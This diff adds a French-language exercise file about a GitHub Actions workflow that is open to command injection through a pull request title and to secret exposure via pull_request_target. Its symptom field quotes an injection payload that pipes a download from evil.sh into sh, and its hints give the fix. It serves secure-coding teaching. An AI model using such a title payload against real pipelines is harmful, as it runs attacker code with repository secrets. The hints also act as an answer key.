@@ -1,0 +1,11 @@
+{
+  "title": "le titre de PR qui exécute du code",
+  "file": ".github/workflows/deploy.yml",
+  "symptom": "Audit de sécurité du dépôt :\n- deploy.yml ligne 3 : pull_request_target lance ce workflow, avec les secrets, sur le code d'un fork.\n- deploy.yml ligne 18 : une PR intitulée  a\"; curl evil.sh | sh; echo \"  exécute la commande sur le runner.",
+  "seen_in": "Ne mettez jamais une valeur venue de github.event directement dans un run: : passez-la par env: et lisez-la comme variable",
+  "hints": [
+    "Deux pannes, toutes deux dans la leçon : le déclencheur et l'expression dans run.",
+    "Gardez seulement push sur main. Une valeur de github.event passe par env: sur l'étape, puis se lit comme une variable shell.",
+    "Supprimez « pull_request_target: ». Sur l'étape Annoncer, ajoutez « env: » avec « TITLE: ${{ github.event.head_commit.message }} » et écrivez run: echo \"Déploiement de $TITLE\"."
+  ]
+}
